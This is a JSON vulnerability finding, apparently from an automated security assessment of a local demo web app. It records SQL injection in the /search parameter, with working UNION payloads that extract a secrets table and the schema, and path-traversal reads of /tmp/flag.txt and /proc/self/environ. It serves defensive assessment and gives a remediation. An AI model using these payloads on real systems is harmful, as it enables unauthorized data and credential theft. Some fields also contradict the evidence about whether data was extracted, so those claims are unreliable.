@@ -1,0 +1,152 @@
+{
+	"id": "fnd_0240baab",
+	"title": "SQL injection in q parameter on /search (raw SQLite error on single quote)",
+	"severity": "high",
+	"cvss": 7.5,
+	"cwe": "CWE-89",
+	"owasp": "A03:2021",
+	"vuln_class": "sqli",
+	"asset_ids": [
+		"ast_6f1c8a56",
+		"ast_6925081f"
+	],
+	"endpoint": "http://127.0.0.1:18080/search",
+	"parameter": "q",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "None - endpoint is unauthenticated and reachable from the network.",
+	"evidence": [
+		{
+			"id": "ev_6d1b7a87",
+			"kind": "http_response",
+			"title": "SQLi evidence: single quote in q returns raw SQLite error (HTTP 500)",
+			"source": "curl (webscanner manual probe)",
+			"command": "curl -sS -i -m 10 \"http://127.0.0.1:18080/search?q=%27\"",
+			"content": "$ curl -sS -i -m 10 \"http://127.0.0.1:18080/search?q=Welcome\"\nHTTP/1.0 200 OK\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\nDate: Mon, 14 Dec 2026 18:56:31 GMT\nContent-Type: text/html; charset=utf-8\nContent-Length: 451\n\n... \u003ch1\u003eSearch\u003c/h1\u003e\u003cul\u003e\u003cli\u003e#1 \u003cstrong\u003eWelcome\u003c/strong\u003e: This is a demo note.\u003c/li\u003e\u003c/ul\u003e\n\n$ curl -sS -i -m 10 \"http://127.0.0.1:18080/search?q=%27\"\nHTTP/1.0 500 Internal Server Error\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\nDate: Mon, 14 Dec 2026 18:56:31 GMT\nContent-Type: text/plain; charset=utf-8\nContent-Length: 35\n\nSQL error: unrecognized token: \"'\"\n\n$ curl -sS -i -m 10 \"http://127.0.0.1:18080/search?q=%3Cb%3ExocompXss%3C%2Fb%3E\"\nHTTP/1.0 200 OK\nContent-Type: text/html; charset=utf-8\nContent-Length: 393\n... \u003ch1\u003eSearch\u003c/h1\u003e\u003cul\u003e\u003c/ul\u003e   (q is NOT reflected in the HTML)",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_6d1b7a87-evidence.txt",
+			"sha256": "17a015040ecc68c9ff66ea27dc307a987f2b818b21d806b5ef9ceec430532bbc",
+			"size": 800,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 19:59:41"
+		},
+		{
+			"id": "ev_ccc95051",
+			"kind": "http_response",
+			"title": "Escalation: UNION injection extracts the secrets table (flag), not only a SQL error",
+			"source": "webscanner",
+			"command": "curl -sS -i 'http://127.0.0.1:18080/search?q=%27%20AND%201%3D0%20UNION%20SELECT%20id%2C%20%27%5Bsecrets%5D%27%2C%20flag%20FROM%20secrets%20--%20'",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_ccc95051-ev-search-sqli-union-flag.txt",
+			"sha256": "2c1d3d2f7bb53c392fb90bd9a290b36bbe7864a93746ef3ad843a1b55363f8a5",
+			"size": 628,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:11:01"
+		},
+		{
+			"id": "ev_d1148a9f",
+			"kind": "http_response",
+			"title": "Escalation: sqlite_master dump enumerates users/secrets/comments/notes tables",
+			"source": "webscanner",
+			"command": "curl -sS -i 'http://127.0.0.1:18080/search?q=%27%20AND%201%3D0%20UNION%20SELECT%201%2C%27%5Bschema%5D%27%2C%20group_concat%28name%7C%7C%27%3A%27%7C%7Csql%29%20FROM%20sqlite_master%20WHERE%20type%3D%27table%27%20--%20'",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_d1148a9f-ev-search-sqli-schema.sqlite.txt",
+			"sha256": "882d30a8d33285b759e5798d11d298f1b4c6d2f00273ea44156e41ef6e323d15",
+			"size": 1295,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:11:01"
+		},
+		{
+			"id": "ev_2076ffa2",
+			"kind": "poc",
+			"title": "Go reproduction test: TestSQLInjectionInSearchQ (fnd_0240baab)",
+			"source": "reproducer (Nikola Proofix)",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_2076ffa2-sqli_test.go",
+			"sha256": "fdc1fa159ddf83699a01b26e99f50cf1bae66ac14bf2458b1fdad6e48137e14a",
+			"size": 5235,
+			"content_type": "text/x-go",
+			"created_at": "2026-12-14 20:11:17"
+		},
+		{
+			"id": "ev_aad9c7b0",
+			"kind": "http_response",
+			"title": "Captured responses: error-based, baseline, boolean TRUE/FALSE, UNION data-access, reflection control",
+			"source": "Go test harness (exocomp-repro/findings/fnd_0240baab)",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_aad9c7b0-fnd_0240baab_search_sqli.txt",
+			"sha256": "69de1bb9dc52f2d5679b194a746d69d12877969c1f901560ef578145cb5ba811",
+			"size": 4613,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:11:17"
+		},
+		{
+			"id": "ev_404cc598",
+			"kind": "test_run",
+			"title": "Test run: fnd_0240baab SQL-injection reproduction (exit 0)",
+			"source": "reproducer (Nikola Proofix)",
+			"command": "go -C ./work/repro-1 test -v -count=1 ./findings/fnd_0240baab/...",
+			"exit_code": 0,
+			"environment": {
+				"GO_BIN": "go1.27.4 linux/amd64",
+				"REPRO_EVIDENCE_DIR": "./work/repro-1/evidence",
+				"REPRO_TARGET_URL": "http://127.0.0.1:18080",
+				"container": "none (containers.Images returned 0 images; tests executed directly in the sandbox host against 127.0.0.1:18080)"
+			},
+			"content": "$ go -C ./work/repro-1 test -count=1 ./findings/fnd_0240baab/...\nok  \texocomp-repro/findings/fnd_0240baab\t0.006s\nexit code: 0\n\nVerbose run assertion line:\n  fnd_0240baab REPRODUCED: error-based (SQL error: unrecognized token: \"'\"), boolean TRUE/FALSE = 2/0 rows (baseline 1), UNION row rendered as #999 \u003cstrong\u003eexocomp-union-proof\u003c/strong\u003e\n\nObserved (all read-only GETs, no database dump):\n  1) GET /search?q='                        -\u003e 500 text/plain \"SQL error: unrecognized token: \\\"'\\\"\\n\"\n  2) GET /search?q=Welcome                  -\u003e 200, 1 row  (#1 Welcome)\n  3) GET /search?q=' OR '1'='1              -\u003e 200, 2 rows (#1 Welcome, #2 TODO: Find the hidden flag.)\n  4) GET /search?q=x' AND '1'='2            -\u003e 200, 0 rows (\u003cul\u003e\u003c/ul\u003e)\n  5) GET /search?q=' UNION SELECT 999,'exocomp-union-proof','z'--\n                                            -\u003e 200, 3 rows incl. \"#999 \u003cstrong\u003eexocomp-union-proof\u003c/strong\u003e: z\"\n                                               (injected row, id 999 does not exist in the DB)\n  6) GET /search?q=exocomp-union-proof      -\u003e 200, 0 rows (control: q is NOT reflected into the HTML,\n                                               so the marker in step 5 can only have come from the SQL result set)\n\nMinimal data-access proof: the UNION probe shows attacker-supplied column values are\nplaced into the result set, i.e. arbitrary SQL expressions / columns can be read out.\nThe whole database was NOT dumped - only the two pre-existing demo notes and the single\ninjected probe row are displayed.",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_404cc598-evidence.txt",
+			"sha256": "4385f2051c015be090e6516412aabad4419b344494bb031b8ec6b26f82891288",
+			"size": 1524,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:11:17"
+		},
+		{
+			"id": "ev_18b555ca",
+			"kind": "http_response",
+			"title": "Round-2 impact evidence: /search UNION SELECT flag FROM secrets returned #1 [secrets]: EXOCOMP{webapp_path_traversal} (channel c)",
+			"source": "Go test harness (exocomp-repro-2/findings/flag_capture)",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_18b555ca-demo_flag_capture_responses.txt",
+			"sha256": "505351011ce051fb6951d408a5c2dee4686977b3f81ddab865753a6b22292157",
+			"size": 1938,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:15:25"
+		},
+		{
+			"id": "ev_4dcb5be4",
+			"kind": "poc",
+			"title": "Go PoC: TestCaptureDemoFlag (read-only capture of DEMO_FLAG via /search UNION SELECT secrets)",
+			"source": "reproducer (Mira Proofeix, round 2)",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_4dcb5be4-flag_capture_test.go",
+			"sha256": "eed352104c115250e4d3b376e66eaa36e1d0213402c5e57279493a5f5b99bfc4",
+			"size": 4322,
+			"content_type": "text/x-go",
+			"created_at": "2026-12-14 20:15:25"
+		},
+		{
+			"id": "ev_939cff13",
+			"kind": "test_run",
+			"title": "Test run: round-2 DEMO_FLAG capture (exit 0)",
+			"source": "reproducer (Mira Proofeix, round 2)",
+			"command": "go -C ./work/repro-2 test -v -count=1 ./findings/flag_capture/",
+			"exit_code": 0,
+			"environment": {
+				"GO_BIN": "go1.27.4-X:nodwarf5 linux/amd64",
+				"REPRO_EVIDENCE_DIR": "\u003cmodule\u003e/evidence (default, not set explicitly)",
+				"REPRO_TARGET_URL": "http://127.0.0.1:18080",
+				"container": "none (containers.Images: 0 images available); tests executed directly on the sandbox host against http://127.0.0.1:18080",
+				"network": "loopback only to the single in-scope asset; no outbound network used"
+			},
+			"content": "$ go -C ./work/repro-2 test -v -count=1 ./findings/flag_capture/\n=== RUN   TestCaptureDemoFlag\n=== RUN   TestCaptureDemoFlag/a_download_tmp_flag_txt\n=== RUN   TestCaptureDemoFlag/b_download_proc_self_environ\n=== RUN   TestCaptureDemoFlag/c_search_union_secrets_table\n--- PASS: TestCaptureDemoFlag (0.00s)\n    --- PASS: TestCaptureDemoFlag/a_download_tmp_flag_txt (0.00s)\n    --- PASS: TestCaptureDemoFlag/b_download_proc_self_environ (0.00s)\n    --- PASS: TestCaptureDemoFlag/c_search_union_secrets_table (0.00s)\nPASS\nok  \texocomp-repro-2/findings/flag_capture\t0.005s\nexit code: 0\n\nCaptured DEMO_FLAG = EXOCOMP{webapp_path_traversal} via three read-only GET channels:\n  (a) GET /download?file=/tmp/flag.txt              -\u003e 200, body \"EXOCOMP{webapp_path_traversal}\\n\"\n  (b) GET /download?file=/proc/self/environ         -\u003e 200, contains \"DEMO_FLAG=EXOCOMP{webapp_path_traversal}\"\n  (c) GET /search?q=' AND 1=0 UNION SELECT id, '[secrets]', flag FROM secrets --  -\u003e 200, \"#1 [secrets]: EXOCOMP{webapp_path_traversal}\"",
+			"artifact": "./.exocomp/evidence/fnd_0240baab/ev_939cff13-evidence.txt",
+			"sha256": "fad79256ff352553053fba665605863041ff9b1b1a9e9ed0758213b7b3f1da8f",
+			"size": 1016,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:15:25"
+		}
+	],
+	"reproduction": "1) GET http://127.0.0.1:18080/search?q=Welcome -\u003e 200, returns note #1.\n2) GET http://127.0.0.1:18080/search?q=%27 -\u003e HTTP 500 text/plain body: SQL error: unrecognized token: \"'\" - proof that the parameter is concatenated into the SQL statement (SQLite error wording). Only error-based evidence was collected; no data extraction was performed by the scanner.",
+	"impact": "Unauthenticated SQL injection in the notes search: an attacker can alter the query, read arbitrary rows from the application database (e.g. users/credentials tables) and likely bypass authentication or extract the hidden note referenced on the index page.",
+	"remediation": "Use parameterised queries / bound parameters (e.g. sqlite3 execute with placeholders) instead of string concatenation, and return a generic error page rather than raw database error text.",
+	"counterevidence": "",
+	"source_scan_id": "recon-web-manual-curl",
+	"created_at": "2026-12-14 19:59:15",
+	"updated_at": "2026-12-14 20:15:25",
+	"verified_at": "2026-12-14 20:11:18",
+	"verified_by": "Nikola Proofix"
+}
